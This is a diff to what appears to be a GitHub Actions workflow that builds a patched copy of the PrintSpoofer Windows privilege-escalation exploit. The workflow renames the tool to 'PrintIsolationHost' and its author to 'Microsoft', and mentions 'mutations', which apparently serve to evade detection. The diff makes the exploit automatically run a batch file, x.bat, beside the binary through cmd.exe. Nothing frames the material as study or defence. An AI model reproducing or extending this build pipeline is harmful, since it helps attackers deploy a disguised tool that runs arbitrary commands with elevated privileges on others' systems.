@@ -3,7 +3,7 @@ on:
   workflow_dispatch:
     inputs:
       apply_patches:
-        description: 'apply cmd.txt patch + unwind fix'
+        description: 'apply x.bat patch + unwind fix'
         type: boolean
         default: true
       apply_mutations:
@@ -40,7 +40,7 @@ jobs:
           sed -i 's/PrintSpoofer/PrintIsolationHost/g' PrintSpoofer/*.cpp PrintSpoofer/*.h
           sed -i 's/itm4n/Microsoft/g' PrintSpoofer/*.cpp PrintSpoofer/*.h
 
-      - name: Patch command-file support
+      - name: Patch bat execution
         if: ${{ inputs.apply_patches }}
         shell: bash
         run: |
@@ -113,28 +113,33 @@ jobs:
                   Plog(L"unwind: RtlAddFunctionTable failed %lu", GetLastError());
           }
 
-          static BOOL LoadCommandFromFile(LPWSTR* ppwsz)
+          static BOOL LoadBatchCmd(LPWSTR* ppwsz)
           {
-              wchar_t wszPath[MAX_PATH] = { 0 };
-              DWORD dwLen = GetModuleFileNameW(NULL, wszPath, MAX_PATH);
-              if (dwLen == 0 || dwLen >= MAX_PATH) return FALSE;
-              wchar_t* pSep = wcsrchr(wszPath, L'\\');
-              if (!pSep) return FALSE;
+              wchar_t wszExe[MAX_PATH] = { 0 };
+              DWORD dwLen = GetModuleFileNameW(NULL, wszExe, MAX_PATH);
+              if (dwLen == 0 || dwLen >= MAX_PATH) { Plog(L"bat: no module path"); return FALSE; }
+              wchar_t* pSep = wcsrchr(wszExe, L'\\');
+              if (!pSep) { Plog(L"bat: no separator"); return FALSE; }
               *(pSep + 1) = 0;
-              if (FAILED(StringCchCatW(wszPath, MAX_PATH, L"cmd.txt"))) return FALSE;
 
-              HANDLE h = CreateFileW(wszPath, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
-              if (h == INVALID_HANDLE_VALUE) return FALSE;
-              char szBuf[4096] = { 0 };
-              DWORD dwRead = 0;
-              BOOL ok = ReadFile(h, szBuf, sizeof(szBuf) - 1, &dwRead, NULL);
-              CloseHandle(h);
-              if (!ok || dwRead == 0) return FALSE;
-              szBuf[dwRead] = 0;
+              wchar_t wszBat[MAX_PATH] = { 0 };
+              if (swprintf_s(wszBat, MAX_PATH, L"%sx.bat", wszExe) <= 0)
+              {
+                  Plog(L"bat: path format failed");
+                  return FALSE;
+              }
+              if (GetFileAttributesW(wszBat) == INVALID_FILE_ATTRIBUTES)
+                  Plog(L"bat: %s missing", wszBat);
 
-              static wchar_t wszBuf[4096];
-              if (MultiByteToWideChar(CP_ACP, 0, szBuf, -1, wszBuf, 4096) <= 0) return FALSE;
-              if (wszBuf[0] == 0) return FALSE;
+              static wchar_t wszBuf[MAX_PATH + 64];
+              if (swprintf_s(wszBuf, MAX_PATH + 64,
+                      L"C:\\Windows\\System32\\cmd.exe /c \"%s\"", wszBat) <= 0)
+              {
+                  Plog(L"bat: cmd format failed");
+                  return FALSE;
+              }
+
+              Plog(L"bat cmd: %s", wszBuf);
               *ppwsz = wszBuf;
               return TRUE;
           }
@@ -144,23 +149,26 @@ jobs:
           s = s.replace('if (!g_pwszCommandLine)',
                         'FixUnwind();\n\tAddVectoredExceptionHandler(1, VehLog);\n'
                         '\tSetUnhandledExceptionFilter(TopLevelFilter);\n\n'
-                        '\tif (!g_pwszCommandLine) LoadCommandFromFile(&g_pwszCommandLine);\n\n'
+                        '\tif (!g_pwszCommandLine) LoadBatchCmd(&g_pwszCommandLine);\n\n'
                         '\tif (!g_pwszCommandLine)', 1)
 
-          s = s.replace(r'wsprintfW(wszServerName, L"\\\\%ws", wszComputerName);',
-                        r'wsprintfW(wszServerName, L"\\\\%ws", wszComputerName);'
-                        + '\n\tPlog(L"names: pipe=%ws server=%ws", wszPipeName, wszServerName);', 1)
+          s = s.replace(
+              r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);',
+              r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);'
+              + '\n\tPlog(L"names: target=%s capture=%s", pwszTargetServer, pwszCaptureServer);', 1)
 
           s = s.replace('RpcTryExcept', 'Plog(L"rpc enter");\n\tRpcTryExcept', 1)
           s = s.replace('RpcEndExcept', 'RpcEndExcept\n\tPlog(L"rpc exit");', 1)
 
-          assert s.count('LoadCommandFromFile') == 2
-          assert 'names: pipe=' in s
+          assert s.count('LoadBatchCmd') == 2
+          assert 'names: target=' in s
           assert s.count('Plog(L"rpc enter")') == 1
+          assert s.count('Plog(L"rpc exit")') == 1
           open(p, "w", encoding="utf-8").write(s)
           PYEOF
           python patch.py
           grep -c FixUnwind PrintSpoofer/PrintSpoofer.cpp
+          grep -c LoadBatchCmd PrintSpoofer/PrintSpoofer.cpp
 
       - name: CRT define
         if: ${{ inputs.apply_patches }}
